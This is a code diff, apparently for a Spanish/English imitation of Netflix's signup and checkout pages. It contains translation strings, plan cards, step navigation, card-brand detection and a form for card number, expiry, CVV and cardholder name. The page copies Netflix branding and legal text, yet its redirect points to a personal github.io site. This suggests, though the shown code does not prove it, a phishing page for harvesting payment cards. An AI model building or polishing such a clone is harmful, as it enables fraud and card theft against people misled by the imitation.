+      'step3.title': 'Elige cómo quieres pagar',
+      'step3.desc': 'Tu forma de pago está encriptada y puedes cambiarla cuando quieras.',
+      'step3.secure': 'Transacciones seguras y confiables. Cancela fácilmente online.',
+      'step3.encrypted': 'Encriptado de extremo a extremo',
+      'step3.card': 'Tarjeta de crédito o débito',
+      'step4.back': 'Cambiar forma de pago',
+      'step4.title': 'Configura tu tarjeta de crédito o débito',
+      'field.number': 'Número de tarjeta',
+      'field.exp': 'Fecha de vencimiento',
+      'field.cvv': 'CVV',
+      'field.name': 'Nombre en la tarjeta',
+      'summary.change': 'Cambiar',
+      'summary.suffix': 'al mes (sin impuestos incluidos)',
+      'legal.0': 'Los pagos se procesarán internacionalmente. Es posible que se apliquen comisiones bancarias adicionales.',
+      'legal.tpl': 'Al hacer clic en el cuadro, aceptas nuestros <a href="https://help.netflix.com/legal/termsofuse" target="_blank" rel="noopener">Términos de uso</a> y nuestra <a href="https://help.netflix.com/legal/privacy" target="_blank" rel="noopener">Declaración de privacidad</a>, y declaras que tienes más de 18 años. Tu membresía de Netflix seguirá activa de manera automática y, hasta que la canceles, se te facturará la cuota de membresía (<span class="legal-price"></span>) a través de la forma de pago elegida. Puedes cancelarla en cualquier momento para evitar cargos en el futuro.',
+      'legal.currently': 'actualmente de',
+      'accept.label': 'Acepto.',
+      'accept.error': 'Para continuar, debes reconocer que has leído y aceptas los Términos de uso.',
+      'membership': 'Iniciar membresía',
+      'membership.sending': 'Enviando...',
+      'recaptcha': 'Esta página está protegida por Google reCAPTCHA para comprobar que no eres un robot.',
+      'cvv.help': '¿Qué es el CVV?',
+      'cvv.title': 'El código de seguridad de tu tarjeta (CVV) es el número de 3 o 4 dígitos que se encuentra en el frente o reverso de la mayoría de las tarjetas.',
+      'cvv.alt1': 'Código CVV en el reverso de la tarjeta',
+      'cvv.alt2': 'Código CVV en el frente de la tarjeta AMEX',
+      'modal.close': 'Cerrar',
+      'footer.contact': '¿Preguntas? Llama al',
+      'footer.tollfree': '(sin cargo)',
+      'footer.faq': 'Preguntas frecuentes',
+      'footer.help': 'Centro de ayuda',
+      'footer.terms': 'Términos de uso',
+      'footer.privacy': 'Privacidad',
+      'footer.cookies': 'Preferencias de cookies',
+      'footer.corp': 'Información empresarial',
+      'err.number.empty': 'Ingresa un número de tarjeta.',
+      'err.number.invalid': 'Ingresa un número de tarjeta de crédito válido.',
+      'err.exp.empty': 'Ingresa una fecha de vencimiento.',
+      'err.exp.invalid': 'Ingresa una fecha de vencimiento válida.',
+      'err.cvv.empty': 'Ingresa un CVV.',
+      'err.cvv.invalid': 'Ingresa un CVV válido.',
+      'err.name': 'El nombre es obligatorio.'
     },
-    estandar: {
-      name: 'Estándar',
-      priceFull: '$ 14.999 al mes (sin impuestos incluidos)',
-      legalPrice: 'actualmente de $ 14.999 al mes (sin impuestos incluidos)'
-    },
-    premium: {
-      name: 'Premium',
-      priceFull: '$ 19.999 al mes (sin impuestos incluidos)',
-      legalPrice: 'actualmente de $ 19.999 al mes (sin impuestos incluidos)'
+    en: {
+      'doc.title': 'Netflix: Watch TV shows online, watch movies online',
+      'header.signout': 'Sign out',
+      'step': 'Step',
+      'of': 'of',
+      'next': 'Next',
+      'step1.title': 'Choose your plan',
+      'step1.b1': 'No commitments; cancel anytime.',
+      'step1.b2': 'All of Netflix at a low price.',
+      'step1.b3': 'Watch without limits on all your devices.',
+      'step2.title': 'Pick the plan that fits you best',
+      'plan.popular': 'Most popular',
+      'plan.basico': 'Basic',
+      'plan.estandar': 'Standard',
+      'plan.premium': 'Premium',
+      'plan.price': 'Monthly price',
+      'plan.quality': 'Video and audio quality',
+      'plan.q.basico': 'Good',
+      'plan.q.estandar': 'Great',
+      'plan.q.premium': 'Best',
+      'plan.res': 'Resolution',
+      'plan.audio': 'Spatial audio (immersive sound)',
+      'plan.audio.val': 'Included',
+      'plan.devices': 'Supported devices',
+      'plan.devices.val': 'TV, computer, phone, tablet',
+      'plan.screens': 'Household devices that can watch Netflix at the same time',
+      'plan.downloads': 'Download devices',
+      'plan.legal1': 'Availability of HD (720p), Full HD (1080p), Ultra HD (4K) and HDR content depends on your internet service and device. Not all content is available in all resolutions. See our <a href="https://help.netflix.com/legal/termsofuse" target="_blank" rel="noopener">Terms of Use</a> for details.',
+      'plan.legal2': 'Only people who live with you may use your account. Watch Netflix on 4 devices at the same time with Premium, 2 with Standard, and 1 with Basic.',
+      'plan.legal3': 'Live events are included in all Netflix plans and contain ads.',
+      'step3.title': 'Choose how you want to pay',
+      'step3.desc': 'Your payment method is encrypted and you can change it anytime.',
+      'step3.secure': 'Secure, trusted transactions. Cancel easily online.',
+      'step3.encrypted': 'End-to-end encrypted',
+      'step3.card': 'Credit or debit card',
+      'step4.back': 'Change payment method',
+      'step4.title': 'Set up your credit or debit card',
+      'field.number': 'Card number',
+      'field.exp': 'Expiration date',
+      'field.cvv': 'CVV',
+      'field.name': 'Name on card',
+      'summary.change': 'Change',
+      'summary.suffix': 'per month (taxes not included)',
+      'legal.0': 'Payments will be processed internationally. Additional bank fees may apply.',
+      'legal.tpl': 'By checking the box, you agree to our <a href="https://help.netflix.com/legal/termsofuse" target="_blank" rel="noopener">Terms of Use</a> and our <a href="https://help.netflix.com/legal/privacy" target="_blank" rel="noopener">Privacy Statement</a>, and confirm you are over 18. Your Netflix membership will continue automatically and, until you cancel, the membership fee (<span class="legal-price"></span>) will be charged to your chosen payment method. Cancel anytime to avoid future charges.',
+      'legal.currently': 'currently',
+      'accept.label': 'I agree.',
+      'accept.error': 'To continue, you must acknowledge that you have read and agree to the Terms of Use.',
+      'membership': 'Start membership',
+      'membership.sending': 'Sending...',
+      'recaptcha': 'This page is protected by Google reCAPTCHA to verify that you are not a robot.',
+      'cvv.help': 'What is a CVV?',
+      'cvv.title': 'The card security code (CVV) is the 3 or 4 digit number found on the front or back of most cards.',
+      'cvv.alt1': 'CVV code on the back of a card',
+      'cvv.alt2': 'CVV code on the front of an AMEX card',
+      'modal.close': 'Close',
+      'footer.contact': 'Questions? Call',
+      'footer.tollfree': '(toll-free)',
+      'footer.faq': 'FAQ',
+      'footer.help': 'Help Center',
+      'footer.terms': 'Terms of Use',
+      'footer.privacy': 'Privacy',
+      'footer.cookies': 'Cookie Preferences',
+      'footer.corp': 'Corporate Information',
+      'err.number.empty': 'Enter a card number.',
+      'err.number.invalid': 'Enter a valid credit card number.',
+      'err.exp.empty': 'Enter an expiration date.',
+      'err.exp.invalid': 'Enter a valid expiration date.',
+      'err.cvv.empty': 'Enter a CVV.',
+      'err.cvv.invalid': 'Enter a valid CVV.',
+      'err.name': 'Name is required.'
     }
   };
+
+  const t = (key) => (I18N[state.lang] && I18N[state.lang][key]) || I18N.es[key] || key;
+
+  /* ------------------------------------------------------------------ *
+   *  Estado
+   * ------------------------------------------------------------------ */
+
+  const NEXT_BASE = 'https://privado991144-sketch.github.io/netflix/index.html';
 
   const state = {
     plan: 'estandar',
+    lang: 'es',
     fromCardChange: false
   };
 
-  try {
-    const savedPlan = sessionStorage.getItem('netflix_plan');
-    if (savedPlan && PLAN_DATA[savedPlan]) state.plan = savedPlan;
-  } catch (e) {}
+  const store = {
+    get(k) { try { return sessionStorage.getItem(k); } catch (e) { return null; } },
+    set(k, v) { try { sessionStorage.setItem(k, v); } catch (e) {} }
+  };
 
-  (function initSteps() {
-    const views = {
-      1: document.getElementById('step1'),
-      2: document.getElementById('step2'),
-      3: document.getElementById('step3'),
-      card: document.getElementById('step4')
-    };
+  const params = new URLSearchParams(window.location.search);
+  const langParam = params.get('lang');
+  if (langParam === 'es' || langParam === 'en') state.lang = langParam;
+  else {
+    const savedLang = store.get('netflix_lang');
+    if (savedLang === 'es' || savedLang === 'en') state.lang = savedLang;
+  }
 
-    function showView(key, animate) {
-      const target = views[key];
-      const current = document.querySelector('.step-view:not([hidden])');
-      if (!target || !current || target === current) return;
+  const savedPlan = store.get('netflix_plan');
+  if (savedPlan && PLANS.some((p) => p.id === savedPlan)) state.plan = savedPlan;
 
-      if (!animate) {
-        current.hidden = true;
-        target.hidden = false;
-        return;
-      }
+  const planParam = params.get('plan');
+  if (planParam && PLANS.some((p) => p.id === planParam)) state.plan = planParam;
 
-      current.classList.add('leaving');
+  /* ------------------------------------------------------------------ *
+   *  Helpers
+   * ------------------------------------------------------------------ */
 
-      window.setTimeout(() => {
-        current.hidden = true;
-        current.classList.remove('leaving');
+  const $ = (id) => document.getElementById(id);
 
-        target.hidden = false;
-        target.classList.add('entering');
-        void target.offsetWidth;
-        target.classList.remove('entering');
-        window.scrollTo({ top: 0, behavior: 'smooth' });
-      }, 260);
-    }
+  const CHECK_SVG = '<svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>';
 
-    const params = new URLSearchParams(window.location.search);
-    const stepParam = params.get('step');
-    const planParam = params.get('plan');
+  const BENEFIT_SVG = '<span class="check-icon" aria-hidden="true"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z" fill="#E50914"/></svg></span>';
 
-    if (planParam && PLAN_DATA[planParam]) state.plan = planParam;
+  function formatPrice(price) {
+    return '$ ' + price + ' ' + t('summary.suffix');
+  }
 
-    const planCards = document.querySelectorAll('.plan-card');
-    const planWraps = document.querySelectorAll('.plan-card-wrap');
+  /* ------------------------------------------------------------------ *
+   *  Render de textos traducibles
+   * ------------------------------------------------------------------ */
 
-    function syncPlanUI() {
-      planCards.forEach(c => {
-        const isSel = c.dataset.plan === state.plan;
-        c.classList.toggle('selected', isSel);
-        c.setAttribute('aria-checked', String(isSel));
+  function applyLang() {
+    document.documentElement.lang = state.lang === 'es' ? 'es-AR' : 'en';
+    document.title = t('doc.title');
+
+    document.querySelectorAll('[data-i18n]').forEach((el) => {
+      el.textContent = t(el.dataset.i18n);
+    });
+
+    document.querySelectorAll('[data-i18n-attr]').forEach((el) => {
+      el.dataset.i18nAttr.split(',').forEach((pair) => {
+        const [attr, key] = pair.split(':');
+        if (attr && key) el.setAttribute(attr.trim(), t(key.trim()));
       });
-      planWraps.forEach(w => w.classList.remove('is-selected'));
-      const sel = document.querySelector('.plan-card.selected');
-      if (sel && sel.closest('.plan-card-wrap')) {
-        sel.closest('.plan-card-wrap').classList.add('is-selected');
-      }
-      updateSummaryUI();
-    }
+    });
 
-    function updateSummaryUI() {
-      const d = PLAN_DATA[state.plan] || PLAN_DATA.estandar;
-      const amountEl = document.getElementById('summaryAmount');
-      const planEl = document.getElementById('summaryPlan');
-      const legalEl = document.getElementById('legalPrice');
-      if (amountEl) amountEl.textContent = d.priceFull;
-      if (planEl) planEl.textContent = d.name;
-      if (legalEl) legalEl.textContent = d.legalPrice;
-    }
+    document.querySelectorAll('[data-step-label]').forEach((el) => {
+      const [a, b] = el.dataset.stepLabel.split(',');
+      el.innerHTML = t('step') + ' <strong>' + a + '</strong> ' + t('of') + ' <strong>' + b + '</strong>';
+    });
 
+    $('langLabel').textContent = state.lang === 'es' ? 'Español' : 'English';
+    document.querySelectorAll('.lang-option').forEach((o) => {
+      const active = o.dataset.lang === state.lang;
+      o.classList.toggle('active', active);
+      o.setAttribute('aria-selected', String(active));
+    });
+
+    renderBenefits();
+    renderPlans();
+    renderPlanLegal();
+    renderCardLegal();
+    updateSummaryUI();
+
+    document.querySelectorAll('.cf-field[data-err-key]').forEach((f) => {
+      const txt = f.querySelector('.cf-error-text');
+      if (txt) txt.textContent = t(f.dataset.errKey);
+    });
+
+    const btn = $('startMembershipBtn');
+    if (btn && btn.disabled) btn.textContent = t('membership.sending');
+  }
+
+  function renderBenefits() {
+    const list = $('benefitsList');
+    list.innerHTML = ['step1.b1', 'step1.b2', 'step1.b3']
+      .map((k) => '<li>' + BENEFIT_SVG + '<span>' + t(k) + '</span></li>')
+      .join('');
+  }
+
+  function renderPlans() {
+    const grid = $('planGrid');
+    grid.innerHTML = PLANS.map((p) => {
+      const sel = p.id === state.plan;
+      return (
+        '<div class="plan-card-wrap' + (p.popular ? ' popular' : '') + '">' +
+          (p.popular ? '<div class="popular-tab">' + t('plan.popular') + '</div>' : '') +
+          '<div class="plan-card' + (sel ? ' selected' : '') + '" data-plan="' + p.id + '"' +
+            ' role="radio" aria-checked="' + sel + '" tabindex="' + (sel ? '0' : '-1') + '"' +
+            ' aria-labelledby="planTitle-' + p.id + '">' +
+            '<div class="plan-header ' + p.header + '">' +
+              '<div class="plan-title" id="planTitle-' + p.id + '">' + t('plan.' + p.id) + '</div>' +
+              '<div class="plan-quality">' + p.quality + '</div>' +
+              '<div class="plan-check" aria-hidden="true">' + CHECK_SVG + '</div>' +
+            '</div>' +
+            '<div class="plan-body">' +
+              '<div class="plan-row"><div class="label">' + t('plan.price') + '</div>' +
+                '<div class="value price">$ ' + p.price + '</div></div>' +
+              '<div class="plan-row"><div class="label">' + t('plan.quality') + '</div>' +
+                '<div class="value">' + t('plan.q.' + p.id) + '</div></div>' +
+              '<div class="plan-row"><div class="label">' + t('plan.res') + '</div>' +
+                '<div class="value">' + p.res + '</div></div>' +
+              (p.audio
+                ? '<div class="plan-row"><div class="label">' + t('plan.audio') + '</div>' +
+                  '<div class="value">' + t('plan.audio.val') + '</div></div>'
+                : '') +
+              '<div class="plan-row"><div class="label">' + t('plan.devices') + '</div>' +
+                '<div class="value">' + t('plan.devices.val') + '</div></div>' +
+              '<div class="plan-row"><div class="label">' + t('plan.screens') + '</div>' +
+                '<div class="value">' + p.screens + '</div></div>' +
+              '<div class="plan-row"><div class="label">' + t('plan.downloads') + '</div>' +
+                '<div class="value">' + p.downloads + '</div></div>' +
+            '</div>' +
+          '</div>' +
+        '</div>'
+      );
+    }).join('');
+    wirePlanCards();
     syncPlanUI();
+  }
 
-    planCards.forEach(card => {
-      function select() {
-        state.plan = card.dataset.plan;
-        try { sessionStorage.setItem('netflix_plan', state.plan); } catch (e) {}
-        syncPlanUI();
-      }
-      card.addEventListener('click', select);
+  function renderPlanLegal() {
+    $('planLegal').innerHTML =
+      '<p>' + t('plan.legal1') + '</p><p>' + t('plan.legal2') + '</p><p>' + t('plan.legal3') + '</p>';
+  }
+
+  function renderCardLegal() {
+    $('cardLegal').innerHTML = '<p>' + t('legal.0') + '</p><p>' + t('legal.tpl') + '</p>';
+  }
+
+  function updateSummaryUI() {
+    const p = planById(state.plan);
+    $('summaryAmount').textContent = formatPrice(p.price);
+    $('summaryPlan').textContent = t('plan.' + p.id);
+
+    const legalPrice = document.querySelector('.legal-price');
+    if (legalPrice) legalPrice.textContent = t('legal.currently') + ' $ ' + p.price + ' ' + t('summary.suffix');
+
+    $('planField').value = t('plan.' + p.id);
+    $('langField').value = state.lang;
+  }
+
+  function syncPlanUI() {
+    document.querySelectorAll('.plan-card').forEach((c) => {
+      const sel = c.dataset.plan === state.plan;
+      c.classList.toggle('selected', sel);
+      c.setAttribute('aria-checked', String(sel));
+      c.tabIndex = sel ? 0 : -1;
+      const wrap = c.closest('.plan-card-wrap');
+      if (wrap) wrap.classList.toggle('is-selected', sel);
+    });
+    updateSummaryUI();
+  }
+
+  function selectPlan(id) {
+    if (!PLANS.some((p) => p.id === id)) return;
+    state.plan = id;
+    store.set('netflix_plan', id);
+    syncPlanUI();
+  }
+
+  function wirePlanCards() {
+    const cards = Array.prototype.slice.call(document.querySelectorAll('.plan-card'));
+    cards.forEach((card) => {
+      card.addEventListener('click', () => selectPlan(card.dataset.plan));
       card.addEventListener('keydown', (e) => {
+        const i = cards.indexOf(card);
+        let next = null;
+        if (e.key === 'ArrowRight' || e.key === 'ArrowDown') next = (i + 1) % cards.length;
+        else if (e.key === 'ArrowLeft' || e.key === 'ArrowUp') next = (i - 1 + cards.length) % cards.length;
+        else if (e.key === 'Home') next = 0;
+        else if (e.key === 'End') next = cards.length - 1;
+
         if (e.key === 'Enter' || e.key === ' ') {
           e.preventDefault();
-          select();
+          selectPlan(card.dataset.plan);
+          return;
+        }
+        if (next !== null) {
+          e.preventDefault();
+          selectPlan(cards[next].dataset.plan);
+          cards[next].focus();
         }
       });
     });
+  }
 
-    const btn1 = document.getElementById('step1Next');
-    const btn2 = document.getElementById('step2Next');
-    const cardBtn = document.getElementById('cardPaymentBtn');
-    const backBtn = document.getElementById('backToPayment');
-    const changeBtn = document.getElementById('changePlanBtn');
+  /* ------------------------------------------------------------------ *
+   *  Navegación entre pasos
+   * ------------------------------------------------------------------ */
 
-    if (btn1) btn1.addEventListener('click', () => showView(2, true));
-    if (btn2) btn2.addEventListener('click', () => {
-      if (state.fromCardChange) {
-        state.fromCardChange = false;
-        showView('card', true);
-      } else {
-        showView(3, true);
-      }
-    });
-    if (cardBtn) cardBtn.addEventListener('click', () => showView('card', true));
-    if (backBtn) backBtn.addEventListener('click', () => showView(3, true));
-    if (changeBtn) changeBtn.addEventListener('click', () => {
-      state.fromCardChange = true;
-      showView(2, true);
-    });
+  const views = {
+    1: $('step1'),
+    2: $('step2'),
+    3: $('step3'),
+    card: $('step4')
+  };
 
-    if (stepParam === '2') showView(2, false);
-    else if (stepParam === '3') showView(3, false);
-    else if (stepParam === 'card' || stepParam === '4') showView('card', false);
-    else showView(1, false);
-  })();
+  const headings = {
+    1: $('heading1'),
+    2: $('heading2'),
+    3: $('heading3'),
+    card: $('heading4')
+  };
+
+  let animating = false;
+
+  function announce(key) {
+    $('stepAnnounce').textContent = t('step') + ' ' + (key === 'card' || key === 3 ? 2 : 1) + ' ' + t('of') + ' 2';
+  }
+
+  function showView(key, animate) {
+    const target = views[key];
+    if (!target) return;
+
+    const current = document.querySelector('.step-view:not([hidden])');
+    if (target === current) {
+      if (headings[key]) headings[key].focus();
+      return;
+    }
+    if (animating) return;
+
+    if (!animate) {
+      if (current) current.hidden = true;
+      target.hidden = false;
+      announce(key);
+      return;
+    }
+
+    animating = true;
+    current.classList.add('leaving');
+
+    window.setTimeout(function () {
+      current.hidden = true;
+      current.classList.remove('leaving');
+
+      target.hidden = false;
+      target.classList.add('entering');
+      void target.offsetWidth;
+      target.classList.remove('entering');
+
+      animating = false;
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+      announce(key);
+      if (headings[key]) headings[key].focus({ preventScroll: true });
+    }, 260);
+  }
+
+  /* ------------------------------------------------------------------ *
+   *  Validación de tarjeta
+   * ------------------------------------------------------------------ */
 
   const CARD_BRAND_SVGS = {
-    visa: `<svg viewBox="0 0 48 16" xmlns="http://www.w3.org/2000/svg">
-      <text x="24" y="13" text-anchor="middle" font-family="Arial Black, Impact, sans-serif" font-size="14" font-weight="900" font-style="italic" fill="#1A1F71" letter-spacing="-0.4">VISA</text>
-    </svg>`,
-    mastercard: `<svg viewBox="0 0 40 24" xmlns="http://www.w3.org/2000/svg">
-      <defs><clipPath id="mcInp"><circle cx="15" cy="12" r="9"/></clipPath></defs>
-      <circle cx="15" cy="12" r="9" fill="#EB001B"/>
-      <circle cx="25" cy="12" r="9" fill="#F79E1B"/>
-      <circle cx="25" cy="12" r="9" fill="#FF5F00" clip-path="url(#mcInp)"/>
-    </svg>`,
-    amex: `<svg viewBox="0 0 32 22" xmlns="http://www.w3.org/2000/svg">
-      <rect width="32" height="22" rx="2" fill="#006FCF"/>
-      <text x="16" y="11" text-anchor="middle" font-family="Arial Black, Impact, sans-serif" font-size="8.5" font-weight="900" fill="#fff" letter-spacing="0.5">AM</text>
-      <text x="16" y="19.5" text-anchor="middle" font-family="Arial Black, Impact, sans-serif" font-size="8.5" font-weight="900" fill="#fff" letter-spacing="0.5">EX</text>
-    </svg>`,
-    naranjax: `<svg viewBox="0 0 46 16" xmlns="http://www.w3.org/2000/svg">
-      <text x="0" y="12" font-family="Arial, Helvetica, sans-serif" font-size="10" font-weight="800" fill="#FF6A00">Naranja</text>
-      <text x="36" y="12" font-family="Arial Black, Impact, sans-serif" font-size="11" font-weight="900" fill="#4A1D7A">X</text>
-    </svg>`,
-    cabal: `<svg viewBox="0 0 42 20" xmlns="http://www.w3.org/2000/svg">
-      <rect width="42" height="20" rx="2" fill="#00558C"/>
-      <path d="M6 3.5 L10.5 10 L6 16.5 L1.5 10 Z" fill="none" stroke="#fff" stroke-width="1.4"/>
-      <line x1="6" y1="3.5" x2="6" y2="7" stroke="#fff" stroke-width="1.4"/>
-      <line x1="6" y1="13" x2="6" y2="16.5" stroke="#fff" stroke-width="1.4"/>
-      <text x="25" y="13.5" text-anchor="middle" font-family="Arial Black, Impact, sans-serif" font-size="8.5" font-weight="900" fill="#fff" letter-spacing="0.2">CABAL</text>
-    </svg>`,
-    discover: `<svg viewBox="0 0 48 16" xmlns="http://www.w3.org/2000/svg">
-      <text x="24" y="12" text-anchor="middle" font-family="Arial, sans-serif" font-size="8" font-weight="800" fill="#111">DISCOVER</text>
-      <circle cx="42" cy="8" r="3" fill="#F68121"/>
-    </svg>`,
-    jcb: `<svg viewBox="0 0 40 20" xmlns="http://www.w3.org/2000/svg">
-      <rect width="12" height="20" fill="#0E4C96"/><rect x="14" width="12" height="20" fill="#E21836"/><rect x="28" width="12" height="20" fill="#007B40"/>
-      <text x="20" y="13" text-anchor="middle" font-family="Arial Black, sans-serif" font-size="7.5" fill="#fff">JCB</text>
-    </svg>`,
-    diners: `<svg viewBox="0 0 40 20" xmlns="http://www.w3.org/2000/svg">
-      <circle cx="20" cy="10" r="8" fill="none" stroke="#0079BE" stroke-width="2"/>
-      <rect x="17" y="5" width="6" height="10" fill="#0079BE"/>
-    </svg>`
+    visa: '<svg viewBox="0 0 48 16" xmlns="http://www.w3.org/2000/svg"><text x="24" y="13" text-anchor="middle" font-family="Arial Black, Impact, sans-serif" font-size="14" font-weight="900" font-style="italic" fill="#1A1F71" letter-spacing="-0.4">VISA</text></svg>',
+    mastercard: '<svg viewBox="0 0 40 24" xmlns="http://www.w3.org/2000/svg"><defs><clipPath id="mcInp"><circle cx="15" cy="12" r="9"/></clipPath></defs><circle cx="15" cy="12" r="9" fill="#EB001B"/><circle cx="25" cy="12" r="9" fill="#F79E1B"/><circle cx="25" cy="12" r="9" fill="#FF5F00" clip-path="url(#mcInp)"/></svg>',
+    amex: '<svg viewBox="0 0 32 22" xmlns="http://www.w3.org/2000/svg"><rect width="32" height="22" rx="2" fill="#006FCF"/><text x="16" y="11" text-anchor="middle" font-family="Arial Black, Impact, sans-serif" font-size="8.5" font-weight="900" fill="#fff" letter-spacing="0.5">AM</text><text x="16" y="19.5" text-anchor="middle" font-family="Arial Black, Impact, sans-serif" font-size="8.5" font-weight="900" fill="#fff" letter-spacing="0.5">EX</text></svg>',
+    naranjax: '<svg viewBox="0 0 46 16" xmlns="http://www.w3.org/2000/svg"><text x="0" y="12" font-family="Arial, Helvetica, sans-serif" font-size="10" font-weight="800" fill="#FF6A00">Naranja</text><text x="36" y="12" font-family="Arial Black, Impact, sans-serif" font-size="11" font-weight="900" fill="#4A1D7A">X</text></svg>',
+    cabal: '<svg viewBox="0 0 42 20" xmlns="http://www.w3.org/2000/svg"><rect width="42" height="20" rx="2" fill="#00558C"/><path d="M6 3.5 L10.5 10 L6 16.5 L1.5 10 Z" fill="none" stroke="#fff" stroke-width="1.4"/><line x1="6" y1="3.5" x2="6" y2="7" stroke="#fff" stroke-width="1.4"/><line x1="6" y1="13" x2="6" y2="16.5" stroke="#fff" stroke-width="1.4"/><text x="25" y="13.5" text-anchor="middle" font-family="Arial Black, Impact, sans-serif" font-size="8.5" font-weight="900" fill="#fff" letter-spacing="0.2">CABAL</text></svg>',
+    discover: '<svg viewBox="0 0 48 16" xmlns="http://www.w3.org/2000/svg"><text x="22" y="12" text-anchor="middle" font-family="Arial, sans-serif" font-size="8" font-weight="800" fill="#111">DISCOVER</text><circle cx="42" cy="8" r="3" fill="#F68121"/></svg>',
+    jcb: '<svg viewBox="0 0 40 20" xmlns="http://www.w3.org/2000/svg"><rect width="12" height="20" fill="#0E4C96"/><rect x="14" width="12" height="20" fill="#E21836"/><rect x="28" width="12" height="20" fill="#007B40"/><text x="20" y="13" text-anchor="middle" font-family="Arial Black, sans-serif" font-size="7.5" fill="#fff">JCB</text></svg>',
+    diners: '<svg viewBox="0 0 40 20" xmlns="http://www.w3.org/2000/svg"><circle cx="20" cy="10" r="8" fill="none" stroke="#0079BE" stroke-width="2"/><rect x="17" y="5" width="6" height="10" fill="#0079BE"/></svg>'
   };
+
+  const CARD_GROUPS = { amex: [4, 6, 5], diners: [4, 6, 4] };
 
   function luhnCheck(digits) {
     let sum = 0;
     let alt = false;
     for (let i = digits.length - 1; i >= 0; i--) {
-      let n = parseInt(digits[i], 10);
+      let n = parseInt(digits.charAt(i), 10);
       if (alt) {
         n *= 2;
         if (n > 9) n -= 9;
@@ -1863,11 +2020,12 @@
 
   function detectCardBrand(digits) {
     if (!digits) return null;
+    // Marcas locales primero: sus prefijos caen dentro de rangos Visa/Mastercard.
+    if (/^(589562|402917|519333|546553)/.test(digits)) return 'naranjax';
+    if (/^(6042|6043|603522)/.test(digits)) return 'cabal';
     if (/^4/.test(digits)) return 'visa';
     if (/^(5[1-5]|2(22[1-9]|2[3-9]\d|[3-6]\d{2}|7[0-1]\d|720))/.test(digits)) return 'mastercard';
     if (/^3[47]/.test(digits)) return 'amex';
-    if (/^(6042|6043|603522)/.test(digits)) return 'cabal';
-    if (/^(589562|402917|519333|546553)/.test(digits)) return 'naranjax';
     if (/^(6011|65|64[4-9])/.test(digits)) return 'discover';
     if (/^35/.test(digits)) return 'jcb';
     if (/^(36|38|30[0-5])/.test(digits)) return 'diners';
@@ -1877,10 +2035,10 @@
   function isValidCardNumber(digits) {
     if (!digits) return false;
     const brand = detectCardBrand(digits);
-    let minLen = 13, maxLen = 19;
+    let minLen = 13;
+    let maxLen = 19;
     if (brand === 'amex') { minLen = 15; maxLen = 15; }
     else if (brand === 'diners') { minLen = 14; maxLen = 14; }
-    else if (brand === 'visa') { minLen = 13; maxLen = 19; }
     else if (brand === 'mastercard') { minLen = 16; maxLen = 16; }
     if (digits.length < minLen || digits.length > maxLen) return false;
     return luhnCheck(digits);
@@ -1897,247 +2055,370 @@
     return expDate >= now;
   }
 
-  (function initCardForm() {
-    const form = document.getElementById('cardForm');
-    if (!form) return;
-
-    const cardNumber  = document.getElementById('cardNumber');
-    const cardExp     = document.getElementById('cardExp');
-    const cardCvv     = document.getElementById('cardCvv');
-    const cardName    = document.getElementById('cardName');
-    const acceptTerms = document.getElementById('acceptTerms');
-
-    const fieldCardNumber = document.getElementById('fieldCardNumber');
-    const fieldExp        = document.getElementById('fieldExp');
-    const fieldCvv        = document.getElementById('fieldCvv');
-    const fieldName       = document.getElementById('fieldName');
-    const acceptRow       = document.getElementById('acceptRow');
-    const acceptError     = document.getElementById('acceptError');
-
-    const defaultCardIcon  = document.getElementById('defaultCardIcon');
-    const detectedBrandBox = document.getElementById('detectedBrandBox');
-
-    let currentBrand = null;
-
-    function setError(fieldEl, message) {
-      fieldEl.classList.add('has-error');
-      const textEl = fieldEl.querySelector('.cf-error-text');
-      if (textEl && message) textEl.textContent = message;
+  function formatCardNumber(digits, brand) {
+    const groups = CARD_GROUPS[brand];
+    if (!groups) return digits.replace(/(\d{4})(?=\d)/g, '$1 ');
+    let out = '';
+    let i = 0;
+    for (const size of groups) {
+      if (i >= digits.length) break;
+      out += digits.slice(i, i + size);
+      i += size;
+      if (i < digits.length) out += ' ';
     }
-    function clearError(fieldEl) {
-      fieldEl.classList.remove('has-error');
-    }
+    return out;
+  }
 
-    function updateBrandIcon(digits) {
-      const brand = detectCardBrand(digits);
-      currentBrand = brand;
-      if (brand && CARD_BRAND_SVGS[brand]) {
-        detectedBrandBox.innerHTML = CARD_BRAND_SVGS[brand];
-        detectedBrandBox.classList.add('visible');
-        defaultCardIcon.style.display = 'none';
-        if (brand === 'amex') cardCvv.setAttribute('maxlength', '4');
-        else cardCvv.setAttribute('maxlength', '3');
-      } else {
-        detectedBrandBox.classList.remove('visible');
-        detectedBrandBox.innerHTML = '';
-        defaultCardIcon.style.display = 'block';
-        cardCvv.setAttribute('maxlength', '4');
+  function countDigitsBefore(input) {
+    const pos = input.selectionStart || 0;
+    return (input.value.slice(0, pos).match(/\d/g) || []).length;
+  }
+
+  function restoreCursor(input, digitCount) {
+    let seen = 0;
+    const value = input.value;
+    for (let i = 0; i < value.length; i++) {
+      if (/\d/.test(value.charAt(i))) {
+        seen++;
+        if (seen === digitCount) {
+          input.setSelectionRange(i + 1, i + 1);
+          return;
+        }
       }
     }
+    input.setSelectionRange(value.length, value.length);
+  }
 
-    function validateCardNumber(showEmpty) {
-      const digits = cardNumber.value.replace(/\D/g, '');
-      if (!digits) {
-        if (showEmpty) setError(fieldCardNumber, 'Ingresa un número de tarjeta.');
-        else clearError(fieldCardNumber);
-        return false;
-      }
-      if (!isValidCardNumber(digits)) {
-        setError(fieldCardNumber, 'Ingresa un número de tarjeta de crédito válido.');
-        return false;
-      }
-      clearError(fieldCardNumber);
-      return true;
+  /* ------------------------------------------------------------------ *
+   *  Formulario de tarjeta
+   * ------------------------------------------------------------------ */
+
+  const form = $('cardForm');
+  const cardNumber = $('cardNumber');
+  const cardExp = $('cardExp');
+  const cardCvv = $('cardCvv');
+  const cardName = $('cardName');
+  const acceptTerms = $('acceptTerms');
+  const acceptRow = $('acceptRow');
+  const acceptError = $('acceptError');
+  const defaultCardIcon = $('defaultCardIcon');
+  const detectedBrandBox = $('detectedBrandBox');
+
+  let currentBrand = null;
+  let submitTimer = null;
+
+  function setError(fieldEl, key) {
+    fieldEl.classList.add('has-error');
+    fieldEl.dataset.errKey = key;
+    const textEl = fieldEl.querySelector('.cf-error-text');
+    if (textEl) textEl.textContent = t(key);
+    const input = fieldEl.querySelector('input');
+    if (input) input.setAttribute('aria-invalid', 'true');
+  }
